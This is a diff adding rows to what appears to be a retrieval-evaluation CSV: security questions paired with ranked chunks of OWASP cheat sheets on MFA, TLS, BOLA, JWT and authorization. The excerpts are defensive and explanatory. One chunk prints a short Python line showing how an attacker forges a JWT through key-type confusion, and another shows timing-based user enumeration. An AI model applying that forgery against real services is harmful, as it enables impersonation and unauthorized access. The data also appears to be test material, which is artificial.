+5. Let the user create a new password and confirm it. Ensure that the same password policy used elsewhere in the application is applied.
+
+### Offline Methods
+
+Offline methods differ from other methods by allowing the user to reset their password without requesting a special identifier (such as a token or PIN) from the backend. However, authentication still needs to be conducted by the backend to ensure that the request is legitimate. Offline methods provide a certain identifier either on registration, or when the user wishes to configure it.
+
+These identifiers should be stored offline and in"
+"What does multifactor authentication add, and which factor types can it combine?",1,owasp_multifactor_authentication.txt:1,0.723880,OWASP Multifactor Authentication Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Multifactor_Authentication_Cheat_Sheet.html,"# Multifactor Authentication Cheat Sheet
+
+## Introduction
+
+Multifactor Authentication (MFA) requires evidence from at least two distinct authentication factors: something you know, something you have, and something you are. Location and other risk signals can inform authentication decisions, but do not substitute for an authentication factor, as explained in [NIST SP 800-63B-4](https://pages.nist.gov/800-63-4/sp800-63b/aal/).
+
+| Factor | Examples |
+|--------|----------|
+| [Something You Know](#something-you-know) | [Passwords and PINs](#passwords-and-pins) |
+| [Something You Have](#something-you-have) | [OTP Tokens](#one-time-password-tokens), [U2F Tokens](#universal-second-factor), [Certificates](#certificates), [Smart Cards](#smart-cards), [SMS and Phone Calls (restricted)](#sms-messages-and-phone-calls) |
+| [Something You Are](#something-you-are) | [Fingerprints, Facial Recognition, Iris Scans](#biometrics), [Behavioral Biometrics](#something-you-do) |
+
+It should be noted that requiring multiple instances of the same authentication factor (such as needing both a password and a PIN) **does not constitute MFA** and offers minimal additional security. The factors used should be independent of each other and should not be able to be compromised by the same attack. While the following sections discuss the disadvantage and weaknesses of various different types of MFA, in many cases these are only relevant against targeted attacks. **Any MFA is better than no MFA**.
+
+## Advantages
+
+The most common way that user accounts get compromised on applications is through weak, re-used or stolen passwords. Despite any technical security controls implemented on the application, users are liable to choose weak passwords, or to use the same password on different applications. As developers or system administrators, it should be assumed that users' passwords will be compromised at some point, and the system should be designed in order to defend against this.
+
+MFA is by far the best defense against the majority of password-related attacks, including brute-force, [credential stuffing](Credential_Stuffing_Prevention_Cheat_Sheet.md) and password spraying, with analysis by Microsoft suggesting that it would have stopped [99.9% of account compromises](https://techcommunity.microsoft.com/t5/Azure-Active-Directory-Identity/Your-Pa-word-doesn-t-matter/ba-p/731984).
+
+## Disadvantages
+
+The biggest disadvantage of MFA is the increase in management complexity for both administrators and end users. Many less technical users may find it difficult to configure and use MFA. Additionally, there are a number of other common issues encountered:
+
+- Types of MFA that require users to have specific hardware can introduce significant costs and administrative overheads.
+- Users may become locked out of their accounts if they lose or are unable to use their other factors.
+- MFA introduces additional complexity into the application.
+- Many MFA solutions add external dependencies to systems, which can introduce security vulnerabilities or single points of failure.
+- Processes implemented to allow users to bypass or reset MFA may be exploitable by attackers.
+- Requiring MFA may prevent some users from accessing the application.
+
+## Quick Recommendations
+
+Exactly when and how MFA is implemented in an application will vary on a number of different factors, including the threat model of the application, the technical level of the users, and the level of administrative control over the users. These need to be considered on a per-application basis.
+
+However, the following recommendations are generally appropriate for most applications, and provide an initial starting point to consider.
+
+- Require some form of"
+"What does multifactor authentication add, and which factor types can it combine?",2,owasp_credential_stuffing_prevention.txt:1,0.640774,OWASP Credential Stuffing Prevention Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Credential_Stuffing_Prevention_Cheat_Sheet.html,"# Credential Stuffing Prevention Cheat Sheet
+
+## Introduction
+
+This cheatsheet covers defenses against two common types of authentication-related attacks: credential stuffing and password spraying. Although these are separate, distinct attacks, in many cases the defenses that would be implemented to protect against them are the same, and they would also be effective at protecting against brute-force attacks.  A summary of these different attacks is listed below:
+
+| Attack Type | Description |
+|-------------|-------------|
+| Brute Force | Testing multiple passwords from dictionary or other source against a single account. |
+| Credential Stuffing | Testing username/password pairs obtained from the breach of another site. |
+| Password Spraying | Testing a single weak password against a large number of different accounts.|
+
+## Multi-Factor Authentication
+
+[Multi-factor authentication (MFA)](Multifactor_Authentication_Cheat_Sheet.md) is by far the best defense against the majority of password-related attacks, including credential stuffing and password spraying, with analysis by Microsoft suggesting that it would have stopped [99.9% of account compromises](https://techcommunity.microsoft.com/t5/Azure-Active-Directory-Identity/Your-Pa-word-doesn-t-matter/ba-p/731984). As such, it should be implemented wherever possible. Historically, depending on the audience of the application, it may not have been practical or feasible to enforce the use of MFA, however with modern browsers and mobile devices now supporting FIDO2 Passkeys and other forms of MFA, it is attainable for most use cases.
+
+In order to balance security and usability, multi-factor authentication can be combined with other techniques to require the 2nd factor only in specific circumstances where there is reason to suspect that the login attempt may not be legitimate, such as a login from:
+
+- A new browser/device or IP address.
+- An unusual country or location.
+- Specific countries that are considered untrusted or typically do not contain users of a service.
+- An IP address that appears on known denylists or is associated with anonymization services, such as proxy or VPN services.
+- An IP address that has tried to login to multiple accounts.
+- A login attempt that appears to be scripted or from a bot rather than a human (i.e. large login volume sourced from a single IP or subnet).
+
+Or an organization may choose to require MFA in the form of a ""step-up"" authentication for the above scenarios during a session combined with a request for a high risk activity such as:
+
+- Large currency transactions
+- Privileged or Administrative configuration changes
+
+Additionally, for enterprise applications, known trusted IP ranges could be added to an allowlist so that MFA is not required when users connect from these ranges.
+
+## Alternative Defenses
+
+Where it is not possible to implement MFA, there are many alternative defenses that can be used to protect against credential stuffing and password spraying. In isolation none of these are as effective as MFA, however multiple, layered defenses can provide a reasonable degree of protection. In many cases, these mechanisms will also protect against brute-force or password spraying attacks.
+
+Where an application has multiple user roles, it may be appropriate to implement different defenses for different roles. For example, it may not"
+"What does multifactor authentication add, and which factor types can it combine?",3,cisa_mfa_tip_sheet.txt:1,0.632105,Secure Our World: MFA Tip Sheet,https://www.cisa.gov/sites/default/files/2024-09/Secure-Our-World-MFA-Tip-Sheet.pdf,"An added account sign-in check
+
+Multifactor authentication adds a separate sign-in check beyond a password. For example, the second check may come from an authenticator app or a security key. A stolen password is then insufficient to complete sign-in by itself. Enable MFA for accounts and services that offer it, including email, financial accounts, and work or school accounts.
+
+Choose stronger options, such as a security key, where supported. A sign-in approval prompt can correspond to a real attempt to access an account, so approve it only when you initiated the sign-in. MFA settings are often available under an account's security options."
+"What is TLS used for, and what should a secure service do with it?",1,owasp_transport_layer_security.txt:1,0.630192,OWASP Transport Layer Security Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Transport_Layer_Security_Cheat_Sheet.html,"# Transport Layer Security Cheat Sheet
+
+## Introduction
+
+This cheat sheet provides guidance on implementing transport layer protection for applications using Transport Layer Security (TLS). It primarily focuses on how to use TLS to protect clients connecting to a web application over HTTPS, though much of this guidance is also applicable to other uses of TLS. When correctly implemented, TLS can provide several security benefits:
+
+- **Confidentiality**: Provides protection against attackers reading the contents of the traffic.
+- **Integrity**: Provides protection against traffic tampering, such as an attacker modifying or replaying intercepted requests against the server.
+- **[Authentication](Authentication_Cheat_Sheet.md)**: Enables the client to confirm they are connected to the legitimate server. Note that the identity of the client is not verified unless [client certificates](#client-certificates-and-mutual-tls) are employed.
+
+### SSL vs TLS
+
+Secure Socket Layer (SSL) was the original protocol that was used to provide encryption for HTTP traffic, in the form of HTTPS. There were two publicly released versions of SSL - versions 2 and 3. Both of these have serious cryptographic weaknesses and should no longer be used.
+
+For [various reasons](https://tim.dierks.org/2014/05/security-standards-and-name-changes-in.html) the next version of the protocol (effectively SSL 3.1) was named Transport Layer Security (TLS) version 1.0. Subsequently TLS versions 1.1, 1.2 and 1.3 have been released.
+
+The terms ""SSL"", ""SSL/TLS"" and ""TLS"" are frequently used interchangeably, and in many cases ""SSL"" is used when referring to the more modern TLS protocol. This cheat sheet will use the term ""TLS"" except where referring to the legacy protocols.
+
+## Server Configuration
+
+### Only Support Strong Protocols
+
+Web applications must default to **TLS 1.3** and may support TLS 1.2 for compatibility. **TLS 1.0 and TLS 1.1 are formally deprecated by [RFC 8996](https://datatracker.ietf.org/doc/html/rfc8996) (March 2021) and must be disabled.** They are also forbidden by [PCI DSS](https://www.pcisecuritystandards.org/documents/Migrating-from-SSL-Early-TLS-Info-Supp-v1_1.pdf), disallowed by NIST SP 800-52 Rev. 2, and removed from all mainstream browsers. SSLv2 and SSLv3 must always be disabled.
+
+If interoperability with end-of-life clients is a hard business requirement, isolate them on a dedicated endpoint with no access to sensitive data — do not weaken the primary endpoint. The [""TLS_FALLBACK_SCSV"" extension](https://tools.ietf.org/html/rfc7507) should be enabled to prevent protocol downgrade attacks.
+
+### Only Support Strong Ciphers
+
+There are a large number of different ciphers (or cipher suites) that are supported by TLS, that provide varying levels of security.
+
+For TLS 1.3, use the standard AEAD cipher suites (AES‑GCM or ChaCha20‑Poly1305).
+
+If TLS 1.2 is still required, prefer AEAD‑based suites there as well and avoid CBC‑mode ciphers. At a minimum, the following types of [ciphersuites](https://ciphersuite.info/) should always be disabled:
+
+- Null ciphers;
+- Anonymous ciphers (`TLS_*_anon_*`);
+- EXPORT ciphers (`TLS_*_EXPORT_*`);
+- RSA key transport (`TLS_RSA_*`) and static Diffie-Hellman key agreement (`TLS_DH_*`, `TLS_ECDH_*`), which [do not provide forward secrecy](https://www.rfc-editor.org/rfc/rfc9325.html#section-4.1).
+
+For TLS 1.2, prefer [ECDHE cipher suites with authenticated encryption](https://www.rfc-editor.org/rfc/rfc9325.html#section-4.2). Ephemeral Diffie-Hellman provides forward secrecy; finite-field DHE suites (`TLS_DHE_*`) are nevertheless discouraged in TLS 1.2 because of construction and parameter-negotiation weaknesses, as explained in [RFC 9325 Section 4.1](https://www.rfc-editor.org/rfc/rfc9325.html#section-4.1).
+
+The Mozilla Foundation provides an [easy-to-use secure configuration generator](https://ssl-config.mozilla.org/) for web, database and"
+"What is TLS used for, and what should a secure service do with it?",2,owasp_authentication.txt:5,0.540229,OWASP Authentication Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Authentication_Cheat_Sheet.html,"The user is not easily scared by the process of installing TLS certificates on their browser, or there will be someone, probably from IT support, who will do this for the user.
+- The website requires an extra step of security.
+- It is also a good thing to use when the website is for an intranet of a company or organization.
+
+It is generally not a good idea to use this method for widely and publicly available websites that will have an average user. For example, it wouldn't be a good idea to implement this for a website like Facebook. While this technique can prevent the user from having to type a password (thus protecting against an average keylogger from stealing it), it is still considered a good idea to consider using both a password and TLS client authentication combined.
+
+Additionally, if the client is behind an enterprise proxy that performs SSL/TLS decryption, this will break certificate authentication unless the site is allowed on the proxy.
+
+For more information, see: [Client-authenticated TLS handshake](https://en.wikipedia.org/wiki/Transport_Layer_Security#Client-authenticated_TLS_handshake)
+
+### Authentication and Error Messages
+
+Incorrectly implemented error messages in the case of authentication functionality can be used for the purposes of user ID and password enumeration. An application should respond (both HTTP and HTML) in a generic manner.
+
+#### Authentication Responses
+
+Using any of the authentication mechanisms (login, password reset, or password recovery), an application must respond with a generic error message regardless of whether:
+
+- The user ID or password was incorrect.
+- The account does not exist.
+- The account is locked or disabled.
+
+The account registration feature should also be taken into consideration, and the same approach of a generic error message can be applied regarding the case in which the user exists.
+
+The objective is to prevent the creation of a [discrepancy factor](https://cwe.mitre.org/data/definitions/204.html), allowing an attacker to mount a user enumeration action against the application.
+
+It is interesting to note that the business logic itself can bring a discrepancy factor related to the processing time taken. Indeed, depending on the implementation, the processing time can be significantly different according to the case (success vs failure) allowing an attacker to mount a [time-based attack](https://en.wikipedia.org/wiki/Timing_attack) (delta of some seconds for example).
+
+Example using pseudo-code for a login feature:
+
+- First implementation using the ""quick exit"" approach
+
+```text
+IF USER_EXISTS(username) THEN
+    password_hash=HASH(password)
+    IS_VALID=LOOKUP_CREDENTIALS_IN_STORE(username, password_hash)
+    IF NOT IS_VALID THEN
+        RETURN Error(""Invalid Username or Password!"")
+    ENDIF
+ELSE
+   RETURN Error(""Invalid Username or Password!"")
+ENDIF
+```
+
+It can be clearly seen that if the user doesn't exist, the application will directly throw an error. Otherwise, when the user exists and the password doesn't, it is apparent that there will be more processing before the application errors out. In return, the response time will be different for the same error, allowing the attacker to differentiate between a wrong username and a wrong password.
+
+- Second implementation without relying on the ""quick exit"" approach:
+
+```text
+password_hash=HASH(password)
+IS_VALID=LOOKUP_CREDENTIALS_IN_STORE(username, password_hash)
+IF NOT IS_VALID THEN
+   RETURN Error(""Invalid Username or Password!"")
+ENDIF
+```
+
+This"
+"What is TLS used for, and what should a secure service do with it?",3,owasp_transport_layer_security.txt:2,0.538382,OWASP Transport Layer Security Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Transport_Layer_Security_Cheat_Sheet.html,"TLS 1.2, prefer [ECDHE cipher suites with authenticated encryption](https://www.rfc-editor.org/rfc/rfc9325.html#section-4.2). Ephemeral Diffie-Hellman provides forward secrecy; finite-field DHE suites (`TLS_DHE_*`) are nevertheless discouraged in TLS 1.2 because of construction and parameter-negotiation weaknesses, as explained in [RFC 9325 Section 4.1](https://www.rfc-editor.org/rfc/rfc9325.html#section-4.1).
+
+The Mozilla Foundation provides an [easy-to-use secure configuration generator](https://ssl-config.mozilla.org/) for web, database and mail servers. This tool allows site administrators to select the software they are using and receive a configuration file that is optimized to balance security and compatibility for a wide variety of browser versions and server software.
+
+### Set the appropriate Diffie-Hellman groups
+
+The practice of earlier than TLS 1.3 protocol versions of Diffie-Hellman parameter generation for use by the ephemeral Diffie-Hellman key exchange (signified by the ""DHE"" or ""EDH"" strings in the cipher suite name) had practical issues. For example, the client had no say in the selection of server parameters, meaning it could only unconditionally accept or drop, and the random parameter generation often resulted to denial of service attacks (CVE-2022-40735, CVE-2002-20001).
+
+The `supported_groups` extension is used to negotiate which Diffie-Hellman group are supported:
+
+- the available Finite Field Diffie-Hellman groups are `ffdhe2048`, `ffdhe3072`, `ffdhe4096`, `ffdhe6144`, `ffdhe8192` as specified in [RFC7919](https://www.rfc-editor.org/rfc/rfc7919);
+- Elliptic Curve Diffie-Hellman groups include `x25519`, `prime256v1`, `x448`, `secp384r1`;
+- for post-quantum cryptography, the hybrid [`X25519MLKEM768`](https://www.rfc-editor.org/rfc/rfc10024.html) is currently used.
+
+`X25519MLKEM768` and the other ML-KEM groups require [OpenSSL 3.5 or later](https://docs.openssl.org/3.5/man3/SSL_CTX_set1_curves/#history). Earlier versions, including OpenSSL 3.0, do not recognize the name. If it appears in the NGINX or Apache configurations below, the server refuses to start; an `openssl.cnf` `Groups` line is instead ignored without an error, so none of the groups it lists are applied. Check which OpenSSL version the server uses first (for example with `openssl version` or `nginx -V`), and omit `X25519MLKEM768` from the list on older versions.
+
+For OpenSSL, the list of enabled groups can be configured in `openssl.cnf`. For example
+
+```text
+openssl_conf = openssl_init
+[openssl_init]
+ssl_conf = ssl_module
+[ssl_module]
+system_default = tls_system_default
+[tls_system_default]
+Groups = X25519MLKEM768:x25519:prime256v1:x448:ffdhe2048:ffdhe3072
+```
+
+An Apache configuration would look like
+
+```text
+SSLOpenSSLConfCmd Curves X25519MLKEM768:X25519:prime256v1:secp384r1
+```
+
+The same group on NGINX would look like the following
+
+```text
+ssl_ecdh_curve X25519MLKEM768:X25519:prime256v1:secp384r1;
+```
+
+For TLS 1.2 or earlier versions it is recommended not to set Diffie-Hellman parameters.
+
+### Disable Compression
+
+TLS compression should be disabled in order to protect against a vulnerability (nicknamed [CRIME](https://threatpost.com/crime-attack-uses-compression-ratio-tls-requests-side-channel-hijack-secure-sessions-091312/77006/)) which could potentially allow sensitive information such as session cookies to be recovered by an attacker.
+
+TLS compression is not available in TLS v1.3 for this reason.
+
+### Be Careful With TLS 1.3 Early Data (0-RTT)
+
+TLS 1.3 lets a client that resumes a session send application data in its first flight, called early data or 0-RTT. Unlike the rest of the connection, early data is not protected against replay across connections ([RFC 8446 section 2.3](https://www.rfc-editor.org/rfc/rfc8446.html#section-2.3), [section 8](https://www.rfc-editor.org/rfc/rfc8446.html#section-8)), so an attacker who captures it can send it again and a request with side effects may run twice.
+
+- Leave early data disabled unless the latency gain is needed. For example, nginx's [`ssl_early_data`](https://nginx.org/en/docs/http/ngx_http_ssl_module.html#ssl_early_data) is off by default.
+- Clients only send"
+"What is broken object level authorization (BOLA) in an API, and how can it be prevented?",1,owasp_api_top10_2023_api1_bola.txt:1,0.664822,OWASP API Security Top 10 2023 - API1 Broken Object Level Authorization,https://owasp.org/API-Security/editions/2023/en/0xa1-broken-object-level-authorization/,"# API1:2023 Broken Object Level Authorization
+
+| Threat agents/Attack vectors | Security Weakness | Impacts |
+| - | - | - |
+| API Specific : Exploitability **Easy** | Prevalence **Widespread** : Detectability **Easy** | Technical **Moderate** : Business Specific |
+| Attackers can exploit API endpoints that are vulnerable to broken object-level authorization by manipulating the ID of an object that is sent within the request. Object IDs can be anything from sequential integers, UUIDs, or generic strings. Regardless of the data type, they are easy to identify in the request target (path or query string parameters), request headers, or even as part of the request payload. | This issue is extremely common in API-based applications because the server component usually does not fully track the client’s state, and instead, relies more on parameters like object IDs, that are sent from the client to decide which objects to access. The server response is usually enough to understand whether the request was successful. | Unauthorized access to other users’ objects can result in data disclosure to unauthorized parties, data loss, or data manipulation. Under certain circumstances, unauthorized access to objects can also lead to full account takeover. |
+
+## Is the API Vulnerable?
+
+Object level authorization is an access control mechanism that is usually
+implemented at the code level to validate that a user can only access the
+objects that they should have permissions to access.
+
+Every API endpoint that receives an ID of an object, and performs any action
+on the object, should implement object-level authorization checks. The checks
+should validate that the logged-in user has permissions to perform the
+requested action on the requested object.
+
+Failures in this mechanism typically lead to unauthorized information
+disclosure, modification, or destruction of all data.
+
+Comparing the user ID of the current session (e.g. by extracting it from the
+JWT token) with the vulnerable ID parameter isn't a sufficient solution to
+solve Broken Object Level Authorization (BOLA). This approach could address
+only a small subset of cases.
+
+In the case of BOLA, it's by design that the user will have access to the
+vulnerable API endpoint/function. The violation happens at the object level,
+by manipulating the ID. If an attacker manages to access an API
+endpoint/function they should not have access to - this is a case of [Broken
+Function Level Authorization][5] (BFLA) rather than BOLA.
+
+## Example Attack Scenarios
+
+### Scenario #1
+
+An e-commerce platform for online stores (shops) provides a listing page with
+the revenue charts for their hosted shops. Inspecting the browser requests, an
+attacker can identify the API endpoints used as a data source for those charts
+and their pattern: `/shops/{shopName}/revenue_data.json`. Using another API
+endpoint, the attacker can get the list of all hosted shop names. With a
+simple script to manipulate the names in the list, replacing `{shopName}` in
+the URL, the attacker gains access to the sales data of thousands of e-commerce
+stores.
+
+### Scenario #2
+
+An automobile manufacturer has enabled remote control of its"
+"What is broken object level authorization (BOLA) in an API, and how can it be prevented?",2,owasp_json_web_token.txt:5,0.503053,OWASP JSON Web Token Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/JSON_Web_Token_Cheat_Sheet.html,"| Actor (delegation, “on behalf of”)     | Audit (logs), risk of invalid actor imputation
+| `scope`         | Token restriction (OAuth 2)            | Authorization
+| `roles`         | User roles                             | Authorization, risk of spoofed cross-issuer authorization
+| `groups`        | User groups                            | Authorization, risk of spoofed cross-issuer authorization
+| `entitlements`  | User entitlements                      | Authorization, risk of spoofed cross-issuer authorization
+| `authorization_details` | Fine grained authorizations    | Authorization, risk of spoofed cross-issuer authorization
+
+See the [JSON Web Token Claims subregistry](https://www.iana.org/assignments/jwt/jwt.xhtml) for a list of standard JWT claims.
+
+Many implementation have built-in support for validating core JWT claims such as `nbf`, `exp`, `iss` and `aud`.
+
+## Threats on JWTs
+
+See [RFC 8725](https://datatracker.ietf.org/doc/html/rfc8725#name-threats-and-vulnerabilities) for a discussion on threats and vulnerabilities related to JWT.
+
+### Unsecured JWTs
+
+Some JWT libraries, [used to accept unsecured JWTs by default](https://auth0.com/blog/critical-vulnerabilities-in-json-web-token-libraries/) (`""alg"":""none""`). In this case, an attacker would be able to forge their own JWTs: depending on the application, they might be able to impersonate arbitrary users, obtains arbitrary authorizations, etc.
+
+This issue should now be fixed in JWT libraries.
+
+Mitigation:
+
+- Make sure that `""alg"":""none""` is not accepted by your JWT parser. It should be disabled by default by recent implementations.
+
+### Key type confusion
+
+Some JWT implementations would accept to use a public key intended for public-key digital signature as if it was a secret key used for MAC verification. In this context, an attacker could forge a MAC-based JWT by using the public key of the real issuer as if it was a secret key.
+
+This threat is also called “key confusion” or “algorithm confusion”.
+
+Example of legitimate token issuance:
+
+```python
+token = jwt.encode(claims, private_key_bytes, algorithm=""ES256"")
+```
+
+Example of attacker forging a token based on key type confusion:
+
+```python
+token = jwt.encode(claims, public_key_bytes, algorithm=""HS256"")
+```
+
+Example of validation potentially vulnerable to key type confusion:
+
+```python
+# If the token is using a MAC, the library might interpret the public key bytes as a MAC secret:
+decoded = jwt.decode(token, public_key_bytes, algorithms=jwt.algorithms.get_default_algorithms())
+```
+
+Note: this issue is [mitigated](https://github.com/jpadilla/pyjwt/commit/9c528670c455b8d948aff95ed50e22940d1ad3fc) in recent versions of the PyJWT library by detecting whether a MAC key appears to be a public key (in PEM of SSH format).
+
+Mitigations (at validation):
+
+- use a library which is not vulnerable to the issue (eg. strong-typing of the type of key);
+- chose the key depending on the requested signature algorithm or validate that the key used for validation is consistent with the signature algorithm;
+- if possible, hardcode the accepted algorithms and do not mix public-key digital signatures algorithms and MAC algorithms.
+
+Example of validation not vulnerable because MAC algorithms are not accepted:
+
+```python
+decoded = jwt.decode(token, public_key_bytes, algorithms=[""ES256""])
+```
+
+Illustrative signature verification using [joserfc's typed key import](https://jose.authlib.org/en/guide/jwk/#import-keys) and a trusted EC public key. [Claim validation](https://jose.authlib.org/en/guide/jwt/#validate-claims) is still required before accepting the token. Replace the example key with your issuer's trusted public key; `encoded` is the received token string.
+
+```python
+from joserfc import jwt, jwk
+
+public_jwk = {
+    ""kty"": ""EC"",
+    ""crv"": ""P-256"",
+    ""x"": ""f83OJ3D2xF1Bg8vub9tLe1gHMzV76e8Tus9uPHvRVEU"",
+    ""y"": ""x_FEzRu9m36HLN_tue659LNpXW6pCyStikYjKIWI5a0"",
+}
+public_key = jwk.import_key(public_jwk)
+decoded = jwt.decode(encoded, public_key,"
+"What is broken object level authorization (BOLA) in an API, and how can it be prevented?",3,owasp_authorization.txt:6,0.486571,OWASP Authorization Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Authorization_Cheat_Sheet.html,"direct objects and direct users (and not just a role), allows for fine-grained permissions. Some systems also support algebraic operators like AND and NOT to express policies like ""if this user has relationship X but not relationship Y with the object, then grant access"".
+
+- **Robustness**. In large projects or when numerous roles are present, it is easy to miss or improperly perform role checks ([OWASP C7: Enforce Access Controls](https://owasp.org/www-project-proactive-controls/v3/en/c7-enforce-access-controls)). This can result in both too much and too little access. This is especially true in RBAC implementations where a role hierarchy is not present and multiple role checks must be chained to have the desired impact (i.e., `if(user.hasAnyRole(""SUPERUSER"", ""ADMIN"", ""ACCT_MANAGER""))` ).
+- **Speed**. In RBAC, ""role explosion"" can occur when a system defines too many roles. If users send their credential and roles through means like HTTP headers, which have size limits, there may not be enough space to include all of the user's roles. A viable workaround to this problem is to only send the user ID, and then the application retrieves the user's roles, but this will increase the latency of every request.
+- **Supports Multi-Tenancy and Cross-Organizational Requests**. RBAC is poorly suited for use cases where distinct organizations or customers will need access to the same set of protected resources. Meeting such requirements with RBAC would require highly cumbersome methods such as configuring rule sets for each customer in a multi-tenant environment or requiring pre-provisioning of identities for cross-organizational requests ([OWASP C7](https://owasp.org/www-project-proactive-controls/v3/en/c7-enforce-access-controls); [NIST SP 800-162](https://nvlpubs.nist.gov/nistpubs/SpecialPublications/NIST.SP.800-162.pdf)). By contrast, as long as attributes are consistently defined, ABAC implementations allow access control decisions to be ""executed and administered in the same or separate infrastructures, while maintaining appropriate levels of security"" ([NIST SP 800-162](https://nvlpubs.nist.gov/nistpubs/SpecialPublications/NIST.SP.800-162.pdf), pg. 6).
+- **Ease of Management**. Although the initial setup for RBAC is often simpler than ABAC, this short-term benefit quickly vanishes as the scale and complexity of a system grows. In the beginning, a couple of simple roles, such as User and Admin, may suffice for some apps, but this is very unlikely to hold true for any length of time in production applications. As roles become more numerous, both testing and auditing, critical processes for establishing trust in one's codebase and logic, become more difficult ([OWASP C7](https://owasp.org/www-project-proactive-controls/v3/en/c7-enforce-access-controls)). By contrast, ABAC and ReBAC are far more expressive, incorporate attributes and Boolean logic that better reflects real-world concerns, are easier to update when access-control needs change, and encourages the separation of policy management from  enforcement and provisioning of identities ([NIST SP 800-162](https://nvlpubs.nist.gov/nistpubs/SpecialPublications/NIST.SP.800-162.pdf); see also [XACML-V3.0](https://docs.oasis-open.org/xacml/3.0/xacml-3.0-core-spec-os-en.html) for a standard that highlights these benefits)
+
+### Ensure Lookup IDs are Not Accessible Even When Guessed or Cannot Be Tampered With
+
+Applications often expose the internal object identifiers (such as an account number or Primary Key in a database) that are used to locate and reference an object. This ID may be exposed as a query parameter, path variable, ""hidden"" form field or elsewhere. For example:
+
+```https://mybank.com/accountTransactions?acct_id=901```
+
+Based on this URL, one could reasonably assume that the application will return"
+What is the difference between authentication and authorization?,1,owasp_authorization.txt:1,0.706113,OWASP Authorization Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Authorization_Cheat_Sheet.html,"# Authorization Cheat Sheet
+
+## Introduction
+
+Authorization may be defined as ""the process of verifying that a requested action or service is approved for a specific entity"" ([NIST](https://csrc.nist.gov/glossary/term/authorization)). Authorization is distinct from authentication which is the process of verifying an entity's identity. When designing and developing a software solution, it is important to keep these distinctions in mind. A user who has been authenticated (perhaps by providing a username and password) is often not authorized to access every resource and perform every action that is technically possible through a system. For example, a web app may have both regular users and admins, with the admins being able to perform actions the average user is not privileged to perform, even though they have been authenticated. Additionally, authentication is not always required for accessing resources; an unauthenticated user may be authorized to access certain public resources, such as an image or login page, or even an entire web app.
+
+The objective of this cheat sheet is to assist developers in implementing authorization logic that is robust, appropriate to the app's business context, maintainable, and scalable. The guidance provided in this cheat sheet should be applicable to all phases of the development lifecycle and flexible enough to meet the needs of diverse development environments.
+
+Flaws related to authorization logic are a notable concern for web apps. Broken Access Control was ranked as the most concerning web security vulnerability in [OWASP's 2021 Top 10](https://owasp.org/Top10/A01_2021-Broken_Access_Control/) and asserted to have a ""High"" likelihood of exploit by [MITRE's CWE program](https://cwe.mitre.org/data/definitions/285.html). Furthermore, according to [Veracode's State of Software Vol. 10](https://www.veracode.com/sites/default/files/pdf/resources/sossreports/state-of-software-security-volume-10-veracode-report.pdf), Access Control was among the more common of OWASP's Top 10 risks to be involved in exploits and security incidents despite being among the least prevalent of those examined.
+
+The potential impact resulting from exploitation of authorization flaws is highly variable, both in form and severity. Attackers may be able to read, create, modify, or delete resources that were meant to be protected (thus jeopardizing their confidentiality, integrity, and/or availability); however, the actual impact of such actions is necessarily linked to the criticality and sensitivity of the compromised resources. Thus, the business cost of a successfully exploited authorization flaw can range from very low to extremely high.
+
+Both entirely unauthenticated outsiders and authenticated (but not necessarily authorized) users can take advantage of authorization weaknesses.  Although honest mistakes or carelessness on the part of non-malicious entities may enable authorization bypasses, malicious intent is typically required for access control threats to be fully realized.  Horizontal privilege escalation (i.e. being able to access another user's resources) is an especially common weakness that an authenticated user may be able to take advantage of. Faults related to authorization control can allow malicious insiders and outsiders alike to view, modify, or delete sensitive resources of all forms (database records, static files, personally identifiable information (PII), etc.) or perform actions, such as creating a new account or initiating a costly order, that they should not be privileged to do. Furthermore, if logging related to access"
+What is the difference between authentication and authorization?,2,owasp_oauth2.txt:5,0.528751,OWASP OAuth2 Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/OAuth2_Cheat_Sheet.html,"associate the access token with certain Resource Servers and every Resource Server is obliged to verify, for every request, whether the access token sent with that request was meant to be used for that particular Resource Server. If not, the Resource Server must refuse to serve the respective request. Clients and Authorization Servers may utilize the parameters ""scope"" and ""resource"", respectively to determine the Resource Server they want to access.
+15. Access tokens are restricted to certain resources and actions on Resource Servers or resources. The Authorization Server should associate the access token with the respective resource and actions and every Resource Server is obliged to verify, for every request, whether the access token sent with that request was meant to be used for that particular action on the particular resource. If not, the Resource Server must refuse to serve the respective request. Clients and Authorization Servers may utilize the parameters ""scope"" and ""authorization_details"" to determine those resources and/or actions.
+
+## Resource Owner Password Credentials Grant
+
+16. The Resource Owner password credentials grant is not used. This grant type insecurely exposes the credentials of the Resource Owner to the client, increasing the attack surface of the application.
+
+## Client Authentication
+
+17. Authorization Servers are using client authentication if possible. It is recommended to use asymmetric (public-key based) methods for client authentication such as mTLS or ""private_key_jwt"" (OpenID Connect). When asymmetric methods for client authentication are used, Authorization Servers do not need to store sensitive symmetric keys, making these methods more robust against several attacks.
+
+## Other Recommendations
+
+18. Authorization Servers do not allow clients to influence their ""client_id"" or ""sub"" value or any other Claim that can be confused with a genuine Resource Owner. It is recommended to use end-to-end TLS.
+19. Authorization responses are not transmitted over unencrypted network connections. Authorization Servers must not allow redirect URIs that use the ""http"" scheme except for native clients that use Loopback Interface Redirection.
+
+## References
+
+- [RFC 9700: Best Current Practice for OAuth 2.0 Security](https://www.rfc-editor.org/rfc/rfc9700.html)
+- [RFC 9449: OAuth 2.0 Demonstrating Proof of Possession (DPoP)](https://www.rfc-editor.org/rfc/rfc9449.html)
+- [RFC 8705: OAuth 2.0 Mutual-TLS Client Authentication and Certificate-Bound Access Tokens](https://www.rfc-editor.org/rfc/rfc8705.html)"
+What is the difference between authentication and authorization?,3,owasp_multifactor_authentication.txt:6,0.491504,OWASP Multifactor Authentication Cheat Sheet,https://cheatsheetseries.owasp.org/cheatsheets/Multifactor_Authentication_Cheat_Sheet.html,"and well understood.
+- Native support in every authentication framework.
+- Easy to implement.
+
+#### Cons
+
+- Users are prone to choosing weak passwords.
+- Passwords are commonly re-used between systems.
+- Susceptible to phishing.
+
+### Security Questions
+
+**Security questions are no longer recognized as an acceptable authentication factor** per [NIST SP 800-63](https://pages.nist.gov/800-63-3/sp800-63b.html). Account recovery is just an alternate way to authenticate so it should be no weaker than regular authentication.
+
